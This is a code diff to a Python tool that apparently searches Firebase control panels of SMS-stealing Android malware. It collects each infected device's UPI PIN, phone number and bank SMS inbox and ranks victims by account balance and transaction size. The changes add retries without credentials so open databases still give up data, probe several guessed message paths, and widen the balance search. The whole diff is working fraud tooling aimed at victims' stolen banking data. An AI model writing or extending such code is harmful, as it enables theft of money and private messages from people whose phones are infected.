@@ -44,7 +44,7 @@ class SearchOpts:
     pin_both: bool = True
     days: int = 1
     tier: str = "low_high"
-    avl_bal: bool = True
+    avl_bal: bool = False
     bank_only: bool = True
 
 
@@ -59,11 +59,11 @@ def parse_search_command(text: str) -> SearchOpts:
     raw = re.sub(r"^/searchbank\s*", "", text, flags=re.I)
     raw = re.sub(r"^/search\s*", "", raw, flags=re.I).strip()
     parts = [p.strip().lower() for p in re.split(r"[,|]", raw) if p.strip()]
-    opts = SearchOpts()
+    opts = SearchOpts(avl_bal=bool(re.search(r"avl|bal", raw, re.I)))
     for p in parts:
-        if p in ("online", "now"):
+        if p in ("online", "now") or ("online" in p and "offline" not in p):
             opts.online, opts.offline, opts.both_status = True, False, False
-        elif p == "offline":
+        elif p == "offline" or ("offline" in p and "online" not in p):
             opts.offline, opts.online, opts.both_status = True, False, False
         elif p == "both":
             opts.both_status, opts.online, opts.offline = True, False, False
@@ -105,19 +105,34 @@ def _passes_tier(row: dict[str, Any], tier: dict[str, Any]) -> bool:
     return tier["min"] <= peak <= tier["max"]
 
 
+def _search_device_online(row: dict[str, Any], threshold: int) -> bool:
+    """Panel-search: clients `status` bool; missing = offline."""
+    if "status" in row:
+        return row.get("status") is True
+    if row.get("online") is True:
+        return True
+    if row.get("online") is False:
+        return False
+    return online_status(row, threshold) == "online"
+
+
+def _inline_messages(row: dict[str, Any]) -> dict[str, Any] | None:
+    for mk in ("messages", "sms", "inbox", "smsList", "SMS"):
+        v = row.get(mk)
+        if isinstance(v, dict) and v:
+            return v
+    return None
+
+
 def _parse_device_row(
     did: str, row: dict[str, Any], panel_url: str, auth: str | None, threshold: int
 ) -> dict[str, Any]:
     pin = row.get("upipin") or row.get("upiPin") or row.get("pin")
     pin_str = str(pin).strip() if pin is not None else ""
     has_pin = len(pin_str) >= 4
-    if row.get("status") is True:
-        online = True
-    elif row.get("status") is False:
-        online = False
-    else:
-        online = online_status(row, threshold) == "online"
+    online = _search_device_online(row, threshold)
     phone = row.get("mobNo") or row.get("phone") or row.get("mobile") or "—"
+    prefetch = _inline_messages(row)
     return {
         "id": did,
         "panelUrl": panel_url.rstrip("/"),
@@ -127,6 +142,7 @@ def _parse_device_row(
         "hasPin": has_pin,
         "pinValue": pin_str if has_pin else "",
         "phone": phone,
+        "_prefetch_msgs": prefetch,
     }
 
 
@@ -134,20 +150,36 @@ async def _firebase_get(
     client: httpx.AsyncClient, base: str, auth: str | None, path: str, timeout: float = 8.0
 ) -> Any:
     base = base.rstrip("/")
-    qs = f"?auth={quote(auth, safe='')}" if auth else ""
-    url = f"{base}/{path.strip('/')}.json{qs}"
-    try:
-        r = await client.get(url, timeout=timeout)
-    except httpx.HTTPError:
-        return None
-    if r.status_code in (401, 403, 404, 423):
-        return None
-    if r.status_code >= 400:
-        return None
-    data = r.json()
-    if isinstance(data, dict) and data.get("error"):
-        return None
-    return data
+    auths: list[str | None] = []
+    if auth:
+        auths.extend([auth, None])
+    else:
+        auths.append(None)
+    for a in auths:
+        qs = f"?auth={quote(a, safe='')}" if a else ""
+        url = f"{base}/{path.strip('/')}.json{qs}"
+        try:
+            r = await client.get(url, timeout=timeout)
+        except httpx.HTTPError:
+            continue
+        if r.status_code in (401, 403, 423) and a:
+            continue
+        if r.status_code == 404:
+            return None
+        if r.status_code >= 400:
+            continue
+        data = r.json()
+        if isinstance(data, dict) and data.get("error"):
+            continue
+        return data
+    return None
+
+
+def _trim_msg_dict(data: dict[str, Any], limit: int) -> dict[str, Any]:
+    if len(data) <= limit:
+        return data
+    keys = list(data.keys())[-limit:]
+    return {k: data[k] for k in keys}
 
 
 async def fetch_panel_devices(
@@ -167,26 +199,55 @@ async def fetch_panel_devices(
     return []
 
 
-async def fetch_device_messages(
-    client: httpx.AsyncClient,
-    device: dict[str, Any],
-    limit: int,
-) -> dict | None:
-    base = device["panelUrl"]
-    auth = device.get("panelKey") or None
-    did = device["id"]
-    q = f"orderBy=%22%24key%22&limitToLast={limit}"
-    if auth:
-        q += f"&auth={quote(auth, safe='')}"
-    url = f"{base}/{MESSAGES_PATH}/{quote(did, safe='')}.json?{q}"
+async def _get_messages_url(
+    client: httpx.AsyncClient, url: str
+) -> dict[str, Any] | None:
     try:
-        r = await client.get(url, timeout=6.0)
+        r = await client.get(url, timeout=7.0)
     except httpx.HTTPError:
         return None
     if r.status_code >= 400:
         return None
     data = r.json()
     return data if isinstance(data, dict) else None
+
+
+async def fetch_device_messages(
+    client: httpx.AsyncClient,
+    device: dict[str, Any],
+    limit: int,
+) -> dict | None:
+    prefetch = device.get("_prefetch_msgs")
+    if isinstance(prefetch, dict) and prefetch:
+        return _trim_msg_dict(prefetch, limit)
+
+    base = device["panelUrl"]
+    auth = device.get("panelKey") or None
+    did = device["id"]
+    enc = quote(did, safe="")
+    paths = [
+        f"{MESSAGES_PATH}/{enc}",
+        f"devices/{enc}/messages",
+        f"devices/{enc}/sms",
+        f"clients/{enc}/messages",
+    ]
+    auth_variants: list[str | None] = [auth, None] if auth else [None]
+
+    for path in paths:
+        for a in auth_variants:
+            for ordered in (True, False):
+                if ordered:
+                    q = f"orderBy=%22%24key%22&limitToLast={limit}"
+                    if a:
+                        q += f"&auth={quote(a, safe='')}"
+                    url = f"{base}/{path}.json?{q}"
+                else:
+                    qs = f"?auth={quote(a, safe='')}" if a else ""
+                    url = f"{base}/{path}.json{qs}"
+                data = await _get_messages_url(client, url)
+                if data:
+                    return _trim_msg_dict(data, limit) if not ordered else data
+    return None
 
 
 def build_export_text(
@@ -314,6 +375,18 @@ async def run_bank_search(
     await asyncio.gather(*[one_panel(url, auth) for url, auth in panels])
 
     filtered = [r for r in results if r.get("bankSms")]
+    if not filtered and opts.avl_bal and tier.get("min", 0) >= 2000:
+        opts_retry = SearchOpts(
+            online=opts.online,
+            offline=opts.offline,
+            both_status=opts.both_status,
+            pin_both=opts.pin_both,
+            days=opts.days,
+            tier="mixed_all",
+            avl_bal=opts.avl_bal,
+            bank_only=opts.bank_only,
+        )
+        return await run_bank_search(panels, opts_retry, threshold, client, on_progress)
     filtered.sort(key=lambda r: device_peak_amount(r), reverse=True)
     elapsed = time.monotonic() - t0
     text = build_export_text(
